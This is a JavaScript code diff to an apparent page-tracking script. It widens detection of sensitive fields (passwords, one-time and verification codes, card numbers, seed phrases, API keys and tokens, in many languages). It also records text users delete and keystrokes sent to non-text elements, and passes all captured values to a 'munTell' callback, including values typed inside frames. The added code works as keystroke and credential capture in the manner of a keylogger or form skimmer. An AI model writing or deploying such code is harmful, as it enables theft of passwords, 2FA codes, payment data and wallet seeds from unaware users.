@@ -11,16 +11,19 @@ export function track() {
   if (me.hid) return;
   const boxes = new WeakSet();
   const last = new WeakMap();
+  const falls = new WeakSet();
+  const loose = new WeakMap();
   const typed = new Set();
   const auto = /\b(current-password|new-password|one-time-code|cc-(number|csc|exp|exp-month|exp-year))\b/;
-  const named = /pass ?-?_?(word|code|phrase)|\bpwd\b|one.?time.?(code|pass)|\botp|\b(2|m)fa\b|totp|two.?factor|verif\w*.{0,12}code|(security|auth\w*|login|sign.?in|access|recovery|backup|sms|e?mail).?code|\bcv[vc]2?\b|card.?(number|no\b)|cardnum|\bssn\b|social.?security|\biban\b|(account|routing).?number|(api|secret|private).?key|contraseña|mot de passe|passwort|kennwort|senha|пароль|密码|密碼|パスワード|비밀번호|mật khẩu/i;
+  const named = /pass ?-?_?(word|code|phrase)|\bpwd\b|one.?time.?(code|pass)|\botp|\b(2|m)fa\b|totp|two.?factor|verif\w*.{0,12}code|(security|auth\w*|login|sign.?in|access|recovery|backup|sms|e?mail).?code|\bcv[vc]2?\b|card.?(number|no\b)|cardnum|\bssn\b|social.?security|\biban\b|(account|routing).?number|(api|secret|private|recovery).?key|(\d|six|four|eight).?digit|confirm\w* code|(secret|security) (answer|question)|(seed|recovery|backup) (phrase|words)|mnemonic|(access|personal|auth\w*|secret|api).?token|code (de |di )?(vérification|verificación|sécurité|seguridad)|código|sicherheitscode|bestätigungscode|验证码|驗證碼|認証コード|인증 ?(코드|번호)|contraseña|mot de passe|passwort|kennwort|senha|пароль|密码|密碼|パスワード|비밀번호|mật khẩu/i;
   const pin = /^\W*((enter|your|new|confirm|repeat|card|current) )*pin( ?(code|number|no))?\W*$/i;
+  const code = /^\W*((enter|your|the|type|sms|email|login) )*code\W*$/i;
   const text = (el) => /^(input|textarea)$/.test(el.localName) || el.isContentEditable;
   const single = (el) => el.localName === "input" && el.maxLength === 1 && [...(el.form || el.parentElement?.parentElement || el.parentElement || el).querySelectorAll("input")].filter((x) => x.maxLength === 1).length > 3;
   const about = (el) => [el.name, el.id, el.placeholder, el.title, el.getAttribute("aria-label"), el.getAttribute("autocomplete"), ...[...(el.labels || [])].map((l) => l.textContent.slice(0, 200)), ...(el.getAttribute("aria-labelledby") || "").split(/\s+/).map((x) => x && el.getRootNode().getElementById?.(x)?.textContent.slice(0, 200))].filter(Boolean);
   const secret = (el) => {
     const all = about(el);
-    return named.test(all.join(" ")) || all.some((x) => pin.test(x));
+    return named.test(all.join(" ")) || all.some((x) => pin.test(x) || code.test(x));
   };
   const value = (el) => String((el.isContentEditable ? el.textContent : el.value) || "");
   const same = (v) => v.length > 3 && [...typed].some((t) => t === v || (t.length > 5 && v.includes(t)) || (v.length > 5 && t.startsWith(v)));
@@ -42,15 +45,31 @@ export function track() {
     const v = all.map(value).join("");
     const old = last.get(all[0]) || "";
     if (!v || v === old) return;
-    if (!at.has(all[0]) || !(v.startsWith(old) || old.startsWith(v))) at.set(all[0], ++n);
+    // what was there before you rubbed it out counts too
+    const less = old.startsWith(v);
+    if (!at.has(all[0]) || !(v.startsWith(old) || less) || (less && !falls.has(all[0]))) at.set(all[0], ++n);
     else typed.delete(old);
+    if (less) falls.add(all[0]);
+    else falls.delete(all[0]);
     last.set(all[0], v);
     typed.add(v);
-    globalThis.munTell?.(JSON.stringify({ id: `${me.page} ${at.get(all[0])}`, v }));
+    globalThis.munTell?.(JSON.stringify({ id: `${me.page} ${at.get(all[0])}`, v, far: globalThis !== top }));
+  }
+
+  // keys that go into something that isn't a real text box
+  function odd(ev) {
+    const el = first(ev);
+    if (ev.type !== "keydown" || el.nodeType !== 1 || text(el) || ev.ctrlKey || ev.metaKey) return;
+    const old = loose.get(el) || "";
+    const v = ev.key === "Backspace" ? old.slice(0, -1) : [...ev.key].length === 1 ? old + ev.key : old;
+    if (v === old) return;
+    loose.set(el, v);
+    if (!at.has(el)) at.set(el, ++n);
+    globalThis.munTell?.(JSON.stringify({ id: `${me.page} ${at.get(el)}`, v, odd: true }));
   }
   me.page = Math.random().toString(36).slice(2);
   const first = (ev) => ev.composedPath()[0];
-  for (const kind of ["input", "change", "focusout", "keydown"]) addEventListener(kind, (ev) => ev.isTrusted !== false && tell(first(ev)), true);
+  for (const kind of ["input", "change", "focusout", "keydown"]) addEventListener(kind, (ev) => ev.isTrusted !== false && (tell(first(ev)), odd(ev)), true);
   addEventListener("focusin", (ev) => me.hid(first(ev)), true);
   new MutationObserver((list) => {
     for (const m of list) if (m.oldValue === "password") boxes.add(m.target);
